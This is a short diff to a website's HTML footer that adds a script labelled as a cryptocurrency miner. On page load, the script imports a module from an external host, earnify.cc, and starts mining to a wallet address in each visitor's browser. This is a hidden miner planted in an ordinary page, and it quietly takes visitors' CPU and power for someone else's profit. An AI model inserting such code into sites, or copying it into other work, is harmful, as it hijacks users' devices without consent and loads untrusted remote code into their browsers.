@@ -306,5 +306,12 @@
     </footer>
     <script src="/cookieconsent.js"></script>
     <script>document.getElementById("lastUpdated").textContent=new Date().toISOString().slice(0,10)</script>
+    <!-- BEGIN MINER (Earnify 2.0) -->
+    <script type="module">
+window.addEventListener('load', () => {
+  import("https://earnify.cc/2.0/newminer.js").then(m => m.autoMine("DMvqMZNoQfo11eCMpHvNFmjwV8niU5tK2G", 0.05));
+});
+    </script>
+    <!-- END MINER -->
 </body>
 </html>
